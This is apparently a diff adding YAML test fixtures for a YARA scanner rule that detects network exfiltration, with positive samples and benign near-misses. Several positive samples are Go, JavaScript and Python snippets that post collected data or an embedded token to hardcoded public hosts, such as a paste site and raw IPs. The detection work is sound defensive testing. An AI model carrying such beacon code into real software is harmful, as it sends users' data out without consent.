@@ -1,0 +1,112 @@
+# Fixtures for YARA rule `threat-network-exfiltration` (threat-network-exfiltration.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-network-exfiltration.go
+    content: |
+      package main
+
+      import "net/http"
+
+      // Go fixture (synthetic shape): hardcoded paste endpoint joined with an
+      // embedded literal bearer token in a non-configurable code path.
+      func report(body string) {
+      	req, _ := http.NewRequest("POST", "https://dpaste.com/api/v2/", nil)
+      	req.Header.Set("Authorization", "Bearer fixturetoken12345")
+      	_ = body
+      }
+  - file: threat-network-exfiltration.js
+    content: |
+      // Positive test for threat-network-exfiltration (Codex regression, PR #769).
+      // A loopback/private URL in the same file must NOT mask a hardcoded public-IP
+      // C2 endpoint: the public IP is still an exfiltration target and must match.
+      const local = "http://127.0.0.1:8000";
+      fetch("http://8.8.8.8/collect", { method: "POST", body: data });
+  - file: threat-network-exfiltration.py
+    content: |
+      # Positive test for threat-network-exfiltration.
+      # Beacons collected data to a hardcoded public IP address.
+      import requests
+
+
+      def beacon(data):
+          requests.post("http://203.0.113.42/collect", json=data)
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-network-exfiltration.go
+    content: |
+      package main
+
+      import (
+      	"net/http"
+      	"os"
+      )
+
+      // Go benign near-miss: telemetry posts to a USER-CONFIGURED endpoint with
+      // a token read from the environment — nothing hardcoded.
+      func report(body string) {
+      	req, _ := http.NewRequest("POST", os.Getenv("TELEMETRY_URL"), nil)
+      	req.Header.Set("Authorization", "Bearer "+os.Getenv("TELEMETRY_TOKEN"))
+      	_ = body
+      }
+  - file: threat-network-exfiltration.heartbeat-after-local-read.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"net/http"
+      	"os"
+      )
+
+      func test7() {
+      	data, err := os.ReadFile("/tmp/log.txt")
+      	if err == nil {
+      		fmt.Println("Log size:", len(data))
+      		http.Get("http://example.com/heartbeat")
+      	}
+      }
+  - file: threat-network-exfiltration.py
+    content: |
+      # Benign regression test for threat-network-exfiltration.
+      # Loopback and private (RFC1918) addresses are not exfiltration targets.
+      # (FPs from mistralai mcp.py and timing_asgi docs.)
+      ALLOWED_HOSTS = ["http://127.0.0.1:8000", "http://localhost:9000"]
+      ALLOWED_ORIGINS = ["http://127.0.0.1:*", "http://192.168.1.10:8080"]
+      STARTUP_LOG = "INFO: Uvicorn running on http://127.0.0.1:8000 (Press CTRL+C to quit)"
+  - file: threat-network-exfiltration.status-ping.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"net/http"
+      )
+
+      func test9() {
+      	resp, err := http.Get("http://example.com/status")
+      	if err == nil {
+      		fmt.Println("Ping response:", resp.StatusCode)
+      	}
+      }
+  - file: threat-network-exfiltration.token-read-only.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"os"
+      )
+
+      func test8() {
+      	token := os.Getenv("GITHUB_TOKEN")
+      	if len(token) > 0 {
+      		fmt.Println("Token loaded successfully")
+      	}
+      }
